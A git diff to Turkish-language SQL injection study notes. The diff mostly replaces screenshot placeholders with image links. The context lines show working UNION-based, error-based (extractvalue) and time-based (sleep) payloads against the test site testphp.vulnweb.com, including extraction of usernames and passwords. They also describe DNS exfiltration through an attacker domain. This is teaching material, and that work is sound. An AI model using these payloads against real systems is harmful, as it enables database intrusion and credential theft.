@@ -387,7 +387,7 @@ UNION’ın bir limitasyonunun olduğundan bahsetmiştik bu da sağdaki SELECT s
 
 şeklinde yazacağız. Fakat karşımıza bir hata geldi.
 
-### SQLI 1 FOTOĞRAFI
+![sqli_1](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_1.png?raw=true)
 
 Hataya baktığımızda kolon sayılarımızın aynı olmadığını söylüyor. Bu hata bize verilmemiş de olabilirdi öyle bir durumda ise kontrol edilecek şey referans noktamıza dönüp dönmediğimizdir. 
 
@@ -421,7 +421,7 @@ her artırmada hata alırken 11 yazdığımızda referans noktamıza geri dönd�
 
 Referans sorgumuz ve yukarıdaki UNION eklenmiş sorgumuzun sonuçlarına baktığımızda sitenin en altında bir fark olduğunu görüyoruz.
 
-# SQLI2 REFERANS VE UNION FOTOGRAFI
+![SQLi_UNION](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_2_union.png?raw=true)
 
 Bu 7,2,9 nedir?
 ```sql
@@ -438,7 +438,7 @@ arkada çalışan sorgu
 SELECT * FROM haberler WHERE id = 1
 UNION SELECT 1,2,3,4,5,6,version(),8,9,10,11 
 ```
-#SQLI3 VERSION FOTOĞRAFI
+![version](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_3_version.png?raw=true)
 
 Fakat ekrana gelen tek sonuç bu değil daha birçok işimizin olmadğı veri de ekrana geliyor. Bunların gelmesini engellemek için de ilk sorgunun cevap dönmemesini sağlamamız gerekiyor. Bunu yapmak için mevcut olmayan bir id yazacağız böylelikle veritabanından sonuç ***empty result*** dönecektir ve bizim karşımıza istediğimiz 2. sorgu haricinde bilgi gelmeyecektir.
 
@@ -448,16 +448,19 @@ UNION SELECT 1,2,3,4,5,6,version(),8,9,10,11
 ```
 > http://testphp.vulnweb.com/listproducts.php?cat=-9999999 UNION SELECT 1,2,3,4,5,6,version(),8,9,10,11
 
-# SQLI4 FOTOĞRAFLARI 
+
+![ilk response](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_4_ilk_response.png?raw=true)
+![unvalid id response](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_4_unvalid_id_response.png?raw=true)
+
 Farklı helper fonksiyonlarını yazarak deneyelim. version() yerine database() yazalım ve veritabanının adına bakalım.
 
 > [testphp.vulnweb.com/listproducts.php?cat=-9999999](http://testphp.vulnweb.com/listproducts.php?cat=-9999999) UNION SELECT 1,2,3,4,5,6,database(),8,9,10,11
 
-# SQLI 5 FOTOĞRAFI
+![sqli 5 png](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_5.png?raw=true)
 
 sorgumuzun sonuna FROM yazıp geliştirip, genişleteceğiz fakat hangi tablo adından hangi verileri çekeceğiz? tablo adı nedir? Nasıl bulacağız? 
 
-# SQLI 6 WORKBENCH
+![workbench](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_6_workbench.png?raw=true)
 MySQL workbench görüldüğü gibi tablo isimlerini biliyor fakat nasıl? Bu mantık bizim de nasıl öğreneceğimizi gösterecek.
 
 İlişkisel her veritabanı sisteminde o sistemdeki tablo, kolon isimlerini barındıran bir sistem bilgi tablosu vardır. mysql için de sorgu:
@@ -472,27 +475,28 @@ Tablo isimlerini alalım
 
 > http://testphp.vulnweb.com/listproducts.php?cat=-9999999 UNION SELECT 1,2,3,4,5,6,table_name,8,9,10,11 FROM information_schema.tables WHERE table_schema = database()
 
-# SQLI 7 TABLO ISIMLERI
+![tablo isimleri](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_7_table_names.png?raw=true)
 
 *****users***** tablosundan isimleri çekmek istiyorsan da
 
 > http://testphp.vulnweb.com/listproducts.php?cat=-9999999 UNION SELECT 1,2,3,4,5,6,column_name,8,9,10,11 FROM information_schema.columns WHERE table_name= ‘users’
 
 
-# sqli_8_users_tablosu
+![users tablosu](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_8_users_tablosu.png?raw=true)
 
 kullanıcı isimlerine (username) erişelim
 
 > http://testphp.vulnweb.com/listproducts.php?cat=-9999999 UNION SELECT 1,2,3,4,5,6,uname,8,9,10,11 FROM users
 
-# sqli_9_uname
+![username tablosu](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_9_uname.png?raw=true)
 kullanıcı adı = test
 
 parolaya erişelim
 
 > http://testphp.vulnweb.com/listproducts.php?cat=-9999999 UNION SELECT 1,2,3,4,5,6,pass,8,9,10,11 FROM users
 
-# sqli_10_pass
+
+![password tablosu](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_10_pass.png?raw=true)
 
 parola = test
 
@@ -501,7 +505,7 @@ parola = test
 
 regex mantığı ile username, password ikilisini aynı anda ayırarak yazdırdık. Birbirinden ayırmak için de MDISEC ifadesini kullandık.
 
-# sqli_11_regex
+![regex](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_11_regex.png?raw=true)
 Daha düzgün bir regex de aşağıdaki şekilde daha programlamatik olarak yazılabilir.
 
 > (.*)::MDISEC::(.*)
@@ -529,25 +533,34 @@ else:
 
 Syntax hatası olduğunda karşımızda direkt olarak bir hata dönüyorsa buradan veri çekmek için güzel bir yol vardır.
 
-# sqli_11_error_based
+![error based](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_11_error_based.png?raw=true)
 normal sorgu sonuna yalnızca tek tırnak koyduğumuzda dönen hata
 SQL Injection öğreniyorsan her zaman bir yanda da query altında egzersiz yapabileceğin bir veritabanı açık bulunsun. 
 
 ExtractValue() helper fonksiyonu ne işe yarıyor: 
 
 Bu fonksiyon parametre olarak XML alıp bu XML’i parse edip belirttiğin filtreye göre değer dönmesini sağlayabiliyorsun.
-# sqli_12_extract
+
+![extract value](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_12_extract.png?raw=true)
 
 Biz örneğimize geri dönecek olursak tek tırnak yerine şunu yazacak olursak 
 
 > [http://testphp.vulnweb.com/listproducts.php?cat=1'mehmet'](http://testphp.vulnweb.com/listproducts.php?cat=1%27mehmet%27)
 
 aldığımız hatada da bir farklılık oluyor. Yazdığımız mehmet ifadesi de gözüküyor.
-# sqli_13_mehmet
+
+![sqli13.png](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_13_mehmet.png?raw=true)
+
 Demek ki mehmet ifadesi veritabanına kadar gidiyor ve veritabanındaki hatada da bulunuyor. Biz bu mehmeti dinamik olarak değiştirip aradığım veri ile buluşturtup veri döndürtsem nasıl olur? Bu yüzden de burada extractvalue() fonksiyonunu kullanacağız.
 
 
-# SQLI 14 rand (rand: xml olmayan rastgele bir değer döndürüyor.) ve 15 subquery (ilk sorguda hata almayı başardık. böylelikle yeni bir yöntem ortaya çıkardık o da : subquery. yeni bir select yazarak database adına eriştik)
+rand: xml olmayan rastgele bir değer döndürüyor.
+![rand](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_14_rand.png?raw=true)
+
+
+![subquery](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_15_subquery.png?raw=true)
+ilk sorguda hata almayı başardık. böylelikle yeni bir yöntem ortaya çıkardık o da : subquery. yeni bir select yazarak database adına eriştik
+
 
 Yani ilk sitemize uyarlarsak
 
@@ -562,7 +575,7 @@ SELECT * FROM haberler WHERE id = extractvalue(rand(), concat(1,(SELECT database
 > http://testphp.vulnweb.com/listproducts.php?cat=extractvalue(rand(), concat(1,(SELECT database())))
 
 
-# sqli_16
+![sqli_16.png](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_16.png?raw=true)
 database adını elde ettik.
 
 ***
@@ -774,7 +787,8 @@ Bunu tek tek yazarak uğraşmak yerine iç içe for döngüsü ile bu denemeleri
 
 *ASCII:* her karakterin bir sayısal karşılığı vardır ve bunun tablosuna ASCII tablosu denir
 
-# sqli_17_ascii
+![ascii table](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_17_ascii.png?raw=true)
+
 Bu tabloda bize gerekli olan kısım yalnızca kırmızı çerçeve içerisindeki 32 ve 127 arasındaki kısım. ikisini topladığımızda 159 yapıyor, düz hesap 160 diyelim. Yukarıda anlattığımız sebepten dolayı tam arada olan sayıyı yani 80’i alalım. 
 
 ```sql
@@ -839,7 +853,9 @@ Bunun anlamı da şudur:
 Bilgisayarın browser’ından HTTP Request çıktı. Evindeki router’dan geçti. Kurumun firewall’undan geçti, load balancer’ından döndü. Aradaki API Gateway’e geldi ……… Sql sorgusu oluştu, veri tabanına verildi ve veritabanı sleep(5) diyene kadar aradaki herkes 5 saniye bekleyecek. Referans noktamızın requestinin ve responsunun arasındaki süre 5 saniyeden fazlaysa sorgun çalıştı demektir. 
 
 Fakat bu 5 saniye tüm server’ı uyutup diğer kullanıcıların kullanımını zorlaştırıp bir DoS etkisi yaratıyor mu? Hayır, veritabanı aynı anda birden fazla sorgu çalıştırabiliyor.
-# sqli_18_sleep
+
+![sleep](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_18_sleep.png?raw=true)
+
 5 yazdık fakat 20 saniye bekledi. Çünkü her entry için çalışıyor ve arkada 4 adet entry (tablo) var. Bunu yalnızca bir tane için yapmak istersek 
 
 ```sql
@@ -862,7 +878,9 @@ Web uygulaması *rabbitmq* adındaki servise gitti senden aldığı değeri push
 
 windows özelinde çalışacak bir örnek:
 
-# sqli_19_outfile (INTO OUTFILE diske bir veri yazıyor) ve  sqli_19_hacker
+![outfile](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_19_outfile.png?raw=true)
+
+![hacker](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_19_hacker.png?raw=true)
 
 hacker.mdise.com domain’ine samba bağlanır. Samba protokolü ile bu domain’in 445’ine gitmeye çalışır. Fakat bu domain’i çözmesi gerekir. Bu yüzden veritabanı işletim sisteminden bu kaynağı istediğinde windows, üzerindeki DNS sunucusuna gidip hacker.mdise.com ‘u soracak. Bunun subdomain’ine subselect sorgusu yazarsak mdise.com’un dns sunucusunda dns sorgusu görürsün. SQL Injection aracılığı ile DNS üzerinden veri çıkarma.
 
@@ -874,7 +892,9 @@ ikinci select sorgusundaki ‘mehmet’ yerine çalıştırmak istediğin sorguy
 
 # KURUMSAL AĞLARDA BU MİMARİ NASILDIR?
 Kendi örneğimize göre kurumsal mimariyi çizelim
-# sqli_20_dmz
+
+
+![dmz](https://github.com/gokhangokcen1/mdisec-notlari/blob/main/web-security-pics/0x1-sqli/sqli_20_dmz.png?raw=true)
 
 DNS haricindekilerin internete çıkışı yoktur. Samba protokolü dışarı çıkamaz. Çıkabilen tek kişi DNS server’dır ve dışarı çıkıp DNS talebini sorabilir. Biz gidip işletim sistemine mdisec.com’u getir dediğinde veritabanı işletim sisteminden bu kaynağı ister. Veritabanı kendi üzerinde ayarlanmış olan DNS sunucusuna sorar, o da dışarı çıkar internette dolaşır. Root DNS’leri dolaşır ve Name Server’a gider. Sen de orada çıkartmak istediğin veriyi görürsün. 
 
